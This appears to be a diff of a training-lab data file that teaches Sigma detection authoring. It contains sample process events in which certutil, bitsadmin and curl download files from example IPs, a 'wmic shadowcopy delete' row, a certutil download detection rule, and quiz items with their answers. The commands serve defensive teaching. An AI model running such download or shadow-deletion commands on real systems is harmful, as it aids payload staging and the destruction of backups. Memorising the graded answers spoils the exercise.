@@ -17,10 +17,10 @@ import type { RoomExperience } from "./types";
 // whose rule was the graded answer).
 // Order: r1, r2 | r3, mx1, r4, mx2 | r5, r6, mx3 | mx4. Readings stay in order 1 to 6.
 //
-// Lab data differs from the graded missions. The block worksheet on Reading 2 uses /transfer with
-// /priority and never the graded switch set, OriginalFileName or windash. The rule anatomy and the
+// Lab data differs from the graded missions. The block worksheet on Reading 2 uses certutil with
+// -urlcache and -f, never bitsadmin, the graded switch set, OriginalFileName or windash. The rule anatomy and the
 // two-SIEM table on Readings 3 and 4 are a certutil and curl download rule, never bitsadmin, so neither
-// shows the graded rule or its KQL. The phrase worksheet's bitsadmin rows teach switch order only. The
+// shows the graded rule or its KQL. The phrase worksheet's certutil rows teach switch order only. The
 // YARA labs are Kestrel's rule with $loop and a [2-6] gap, never the calhelper strings, the decode
 // bytes or the graded count and ceiling; the sequence lab follows Reading 6's PHP webshell (not the
 // calhelper loader) and names no string or value.
@@ -97,7 +97,7 @@ export const SIGMA_YARA_RULE_AUTHORING: RoomExperience = {
         kind: "worksheet",
         title: "Does This Block Fire?",
         prompt: "Sunil's draft block is in the caption over the table. Six process events came in from Pelham's build network: work out which ones it matches.",
-        caption: "selection: Image|endswith '\\bitsadmin.exe' AND CommandLine|contains|all ['/transfer', '/priority'] · condition: selection",
+        caption: "selection: Image|endswith '\\certutil.exe' AND CommandLine|contains|all ['-urlcache', '-f'] · condition: selection",
         primer: {
           title: "Reading One Block",
           fold: true,
@@ -117,18 +117,18 @@ export const SIGMA_YARA_RULE_AUTHORING: RoomExperience = {
         },
         columns: ["Row", "Image", "CommandLine"],
         rows: [
-          ["A", "C:\\Windows\\System32\\bitsadmin.exe", "bitsadmin /transfer fw /priority high http://203.0.113.58/u.bin C:\\ProgramData\\u.bin"],
-          ["B", "C:\\Windows\\System32\\bitsadmin.exe", "bitsadmin /transfer fw /download http://203.0.113.58/u.bin C:\\ProgramData\\u.bin"],
-          ["C", "C:\\Python312\\python.exe", "python fetch.py --note \"bitsadmin /transfer /priority\""],
-          ["D", "C:\\Windows\\System32\\bitsadmin.exe", "BITSADMIN /TRANSFER sync /PRIORITY foreground http://dist.pelham.example/s.msi C:\\Temp\\s.msi"],
-          ["E", "C:\\Temp\\x\\bitsadmin.exe", "bitsadmin /transfer x /priority low http://198.51.100.24/c.dll C:\\Temp\\c.dll"],
-          ["F", "C:\\Windows\\System32\\bitsadmin.exe", "bitsadmin /list /allusers /verbose"],
+          ["A", "C:\\Windows\\System32\\certutil.exe", "certutil -urlcache -split -f http://203.0.113.58/u.bin C:\\ProgramData\\u.bin"],
+          ["B", "C:\\Windows\\System32\\certutil.exe", "certutil -urlcache -split http://203.0.113.58/u.bin C:\\ProgramData\\u.bin"],
+          ["C", "C:\\Python312\\python.exe", "python fetch.py --note \"certutil -urlcache -f\""],
+          ["D", "C:\\Windows\\System32\\certutil.exe", "CERTUTIL -URLCACHE -SPLIT -F http://dist.pelham.example/s.msi C:\\Temp\\s.msi"],
+          ["E", "C:\\Temp\\x\\certutil.exe", "certutil -urlcache -f http://198.51.100.24/c.dll C:\\Temp\\c.dll"],
+          ["F", "C:\\Windows\\System32\\certutil.exe", "certutil -hashfile C:\\Temp\\s.msi SHA256"],
         ],
         questions: [
           { id: "many", q: "How many of the six rows fire?", hint: "Both lines of the block must pass on the same row. Sigma ignores letter case.", answer: ["3", "three"], why: "A, D and E. D is in capitals, and Sigma matching ignores case unless the rule says |cased. B and F each lack an item, and C fails on Image." },
-          { id: "python", q: "Row C's command line holds both items. Does it fire? (yes/no)", hint: "Which program does this event describe?", answer: ["no", "n"], why: "This event is about python.exe. The word bitsadmin is only text passed to it, so the Image line fails." },
+          { id: "python", q: "Row C's command line holds both items. Does it fire? (yes/no)", hint: "Which program does this event describe?", answer: ["no", "n"], why: "This event is about python.exe. The word certutil is only text passed to it, so the Image line fails." },
           { id: "folder", q: "Row E runs from C:\\Temp\\x. Does it fire? (yes/no)", hint: "What does endswith look at?", answer: ["yes", "y"], why: "endswith checks the end of the path, so a copy in any folder still matches, as long as the file keeps that name." },
-          { id: "missing", q: "Row B has /transfer and a URL. Does it fire? (yes/no)", hint: "How many items does |all need?", answer: ["no", "n"], why: "|all needs every listed item, and /priority isn't there." },
+          { id: "missing", q: "Row B has -urlcache and a URL. Does it fire? (yes/no)", hint: "How many items does |all need?", answer: ["no", "n"], why: "|all needs every listed item, and -f isn't there." },
         ],
       },
     ],
@@ -180,8 +180,8 @@ export const SIGMA_YARA_RULE_AUTHORING: RoomExperience = {
         },
         columns: ["#", "Tool", "Command as typed", "What can change"],
         rows: [
-          ["1", "bitsadmin", "bitsadmin /transfer fw /download /priority high http://203.0.113.58/u.bin u.bin", "Switch order"],
-          ["2", "bitsadmin", "bitsadmin /transfer fw /priority high /download http://203.0.113.58/u.bin u.bin", "Switch order"],
+          ["1", "certutil", "certutil -urlcache -split -f http://203.0.113.58/u.bin u.bin", "Switch order"],
+          ["2", "certutil", "certutil -f -urlcache -split http://203.0.113.58/u.bin u.bin", "Switch order"],
           ["3", "curl", "curl -o u.bin http://203.0.113.58/u.bin", "Option order"],
           ["4", "curl", "curl http://203.0.113.58/u.bin -o u.bin", "Option order"],
           ["5", "wmic", "wmic process call create \"notepad.exe\"", "Nothing: alias, then verb"],
@@ -189,8 +189,8 @@ export const SIGMA_YARA_RULE_AUTHORING: RoomExperience = {
           ["7", "wmic", "wmic shadowcopy delete", "Nothing: alias, then verb"],
         ],
         questions: [
-          { id: "phrase", q: "Rows 1 and 2 are the same download. On how many of those two does CommandLine|contains: '/download /priority' fire?", hint: "Look for those characters side by side.", answer: ["1", "one"], why: "Only row 1 has them side by side. Row 2 has the same switches in another order, so one literal phrase misses it." },
-          { id: "words", q: "On how many of those two does CommandLine|contains|all: ['/download', '/priority'] fire?", hint: "Order doesn't matter here.", answer: ["2", "two"], why: "Both items are in both rows, so a change of order changes nothing." },
+          { id: "phrase", q: "Rows 1 and 2 are the same download. On how many of those two does CommandLine|contains: '-split -f' fire?", hint: "Look for those characters side by side.", answer: ["1", "one"], why: "Only row 1 has them side by side. Row 2 has the same switches in another order, so one literal phrase misses it." },
+          { id: "words", q: "On how many of those two does CommandLine|contains|all: ['-split', '-f'] fire?", hint: "Order doesn't matter here.", answer: ["2", "two"], why: "Both items are in both rows, so a change of order changes nothing." },
           { id: "fixed", q: "A rule on row 5 uses one phrase, 'process call create'. Would that phrase still match if the host name changed in a wmic /node: prefix? (yes/no)", hint: "A global switch goes before the alias.", answer: ["yes", "y"], why: "wmic reads alias, then verb, so those words stay together. Where a tool's grammar holds them side by side, one phrase is steady." },
         ],
       },
